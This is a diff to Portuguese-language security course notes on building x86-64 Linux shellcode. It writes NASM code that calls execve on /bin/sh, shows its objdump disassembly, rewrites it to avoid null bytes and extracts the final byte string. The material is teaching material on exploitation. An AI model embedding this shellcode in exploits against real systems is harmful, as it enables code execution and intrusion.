@@ -428,14 +428,14 @@ guarda o falor de retorno do último programa executado.
 
 No arquivo `/usr/include/x86_64-linux-gnu/asm/unistd_64.h`.
 
-
 ```c
 [...]
 #define __NR_execve 59
 #define __NR_exit 60
 [...]
-
 ```
+
+Manual `man execve`.
 
 ```c
 SYNOPSIS
@@ -445,6 +445,7 @@ SYNOPSIS
                   char *const envp[]);
 ```
 
+Adicionando a chamada de sistema para executar o programa `/bin/sh`.
 
 ```nasm
         global _start          ; ponteiro de entrada padrao
@@ -463,27 +464,61 @@ _start: mov rax, 59            ; rax <- execve syscall number
         syscall                ; chamada de sistema
 ```
 
+Utilizando o *assembler* `nasm` e o *linker* `ld`.
+
 ```
 terminal$ nasm -f elf64 shell.asm
 terminal$ ld shell.o -o shell
 ```
 
+Verificando a criação de uma novo processo `sh`.
 
-
-```
-terminal$ ps
+```console
+terminal@security$ ps
     PID TTY          TIME CMD
    2667 pts/0    00:00:00 bash
   10535 pts/0    00:00:00 ps
-terminal$ ./shell 
+terminal@security$ ./shell 
 $ ps      
     PID TTY          TIME CMD
    2667 pts/0    00:00:00 bash
   10537 pts/0    00:00:00 sh
   10538 pts/0    00:00:00 ps
-$ exit
-terminal$
+$ 
 ```
+
+```console
+terminal@security$ objdump -D shell
+
+shell:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+0000000000401000 <_start>:
+  401000:	b8 3b 00 00 00       	mov    $0x3b,%eax
+  401005:	48 bf 00 20 40 00 00 	movabs $0x402000,%rdi
+  40100c:	00 00 00 
+  40100f:	be 00 00 00 00       	mov    $0x0,%esi
+  401014:	ba 00 00 00 00       	mov    $0x0,%edx
+  401019:	0f 05                	syscall 
+  40101b:	b8 3c 00 00 00       	mov    $0x3c,%eax
+  401020:	bf 00 00 00 00       	mov    $0x0,%edi
+  401025:	0f 05                	syscall 
+
+Disassembly of section .data:
+
+0000000000402000 <cmd>:
+  402000:	2f                   	(bad)  
+  402001:	62                   	(bad)  
+  402002:	69                   	.byte 0x69
+  402003:	6e                   	outsb  %ds:(%rsi),(%dx)
+  402004:	2f                   	(bad)  
+  402005:	73 68                	jae    40206f <__bss_start+0x67>
+	...
+```
+
+Por questões de retrocompatibilidade, o registrador `rax` por ter seus *bytes* menos significativos acessados utilizando nomes de outros registradores.
 
 ```
  rax (64 bits)
@@ -497,6 +532,8 @@ terminal$
                                                          al byte
                                                         |--------|
 ```
+
+Reescrevendo o código em linguagem de montagem.
 
 ```nasm
         global _start               ; ponteiro de entrada padrao
@@ -517,10 +554,37 @@ _start:
         syscall                     ; chamada de sistema
 ```
 
+
+
+```console
+terminal@security$ objdump -D shell-dc
+
+shell-dc:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+0000000000401000 <_start>:
+  401000:	48 31 c0             	xor    %rax,%rax
+  401003:	50                   	push   %rax
+  401004:	68 2f 2f 62 69       	pushq  $0x69622f2f
+  401009:	c7 44 24 04 6e 2f 73 	movl   $0x68732f6e,0x4(%rsp)
+  401010:	68 
+  401011:	b0 3b                	mov    $0x3b,%al
+  401013:	48 89 e7             	mov    %rsp,%rdi
+  401016:	48 31 f6             	xor    %rsi,%rsi
+  401019:	48 31 d2             	xor    %rdx,%rdx
+  40101c:	0f 05                	syscall 
+  40101e:	b0 3c                	mov    $0x3c,%al
+  401020:	48 31 ff             	xor    %rdi,%rdi
+  401023:	0f 05                	syscall 
+```
+
+Utilizando o programa utilitário [`extract.awk`](https://github.com/jpzm/class-security/blob/main/util/extract.awk).
+
 ```
 terminal$ objdump -d shell | ./extract.awk
-\x48\x31\xc0\x50\x68\x2f\x2f\x62\x69\xc7\x44\x24\x04\x6e\x2f\x73\x68\xb0\x3b
-\x48\x89\xe7\x48\x31\xf6\x48\x31\xd2\x0f\x05\xb0\x3c\x48\x31\xff\x0f\x05
+\x48\x31\xc0\x50\x68\x2f\x2f\x62\x69\xc7\x44\x24\x04\x6e\x2f\x73\x68\xb0\x3b\x48\x89\xe7\x48\x31\xf6\x48\x31\xd2\x0f\x05\xb0\x3c\x48\x31\xff\x0f\x05
 terminal$
 ```
 
